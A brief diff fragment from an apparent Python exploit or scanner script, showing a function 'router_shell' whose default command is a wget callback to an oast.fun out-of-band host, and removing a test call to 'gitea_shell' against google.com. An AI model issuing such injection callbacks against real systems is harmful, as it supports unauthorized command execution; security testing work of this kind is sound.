@@ -474,5 +474,3 @@ def router_shell(url, cmd="wget uxevjpdxgotuzieikljvgei3yamlmh3ym.oast.fun/"):
 
 
 
-
-gitea_shell('http://www.google.com')
